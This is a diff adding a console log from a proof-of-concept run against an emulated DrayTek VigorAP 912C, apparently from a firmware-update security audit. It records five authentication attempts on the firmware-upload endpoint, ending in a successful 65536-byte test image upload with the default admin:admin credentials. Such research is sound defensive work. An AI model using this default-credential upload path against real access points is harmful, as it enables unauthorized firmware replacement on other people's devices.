@@ -1,0 +1,90 @@
+$ /home/tangzhizhuo/.conda/envs/iotverify/bin/python -I poc/setFwbyApm_poc.py --host 127.0.0.1 --port 50111 --out /home/tangzhizhuo/FirmwareUpdateAudit/cve_reports/DrayTek/VigorAP_912C__B14-10/_work/emu/poc_upload --size 65536
+### 1. no credentials
+> HTTP/1.1 401 Unauthorized
+< HTTP/1.1 401 Unauthorized
+  (366 response bytes, 0.01s)
+
+  WWW-Authenticate: Basic realm="VigorAP912C"
+  Content-Type: text/html
+  body: <html><head><title>Document Error: Unauthorized</title></head>
+		<body><h2>Access Error: Unauthorized</h2>
+		<p>APM Unauthorized</p></body></html>
+
+### 2. wrong password (admin:wrongpw)
+> HTTP/1.1 401 Unauthorized
+< HTTP/1.1 401 Unauthorized
+  (366 response bytes, 0.02s)
+
+  WWW-Authenticate: Basic realm="VigorAP912C"
+  Content-Type: text/html
+  body: <html><head><title>Document Error: Unauthorized</title></head>
+		<body><h2>Access Error: Unauthorized</h2>
+		<p>APM Unauthorized</p></body></html>
+
+### 3. right password in the user field only (admin-as-user:wrongpw), fwsnum=1
+> HTTP/1.1 401 Unauthorized
+< HTTP/1.1 401 Unauthorized
+  (366 response bytes, 0.02s)
+
+  WWW-Authenticate: Basic realm="VigorAP912C"
+  Content-Type: text/html
+  body: <html><head><title>Document Error: Unauthorized</title></head>
+		<body><h2>Access Error: Unauthorized</h2>
+		<p>APM Unauthorized</p></body></html>
+
+### 4. default credentials (admin:admin), bad chunk sequence fwsnum=1 -> nothing staged
+> HTTP/1.1 500 Internal Server Error
+< HTTP/1.1 500 Internal Server Error
+  (36 response bytes, 0.02s)
+
+
+### 5. UPLOAD: default password, fwsnum=0, 65536 byte text image
+> HTTP/1.1 200 OK
+< HTTP/1.1 200 OK
+  (17 response bytes, 0.19s)
+
+
+[
+ {
+  "n": 1,
+  "title": "no credentials",
+  "status": "HTTP/1.1 401 Unauthorized",
+  "bytes": 366,
+  "seconds": 0.01,
+  "error": null
+ },
+ {
+  "n": 2,
+  "title": "wrong password (admin:wrongpw)",
+  "status": "HTTP/1.1 401 Unauthorized",
+  "bytes": 366,
+  "seconds": 0.02,
+  "error": null
+ },
+ {
+  "n": 3,
+  "title": "right password in the user field only (admin-as-user:wrongpw), fwsnum=1",
+  "status": "HTTP/1.1 401 Unauthorized",
+  "bytes": 366,
+  "seconds": 0.02,
+  "error": null
+ },
+ {
+  "n": 4,
+  "title": "default credentials (admin:admin), bad chunk sequence fwsnum=1 -> nothing staged",
+  "status": "HTTP/1.1 500 Internal Server Error",
+  "bytes": 36,
+  "seconds": 0.02,
+  "error": null
+ },
+ {
+  "n": 5,
+  "title": "UPLOAD: default password, fwsnum=0, 65536 byte text image",
+  "status": "HTTP/1.1 200 OK",
+  "bytes": 17,
+  "seconds": 0.19,
+  "error": null
+ }
+]
+
+exit=0
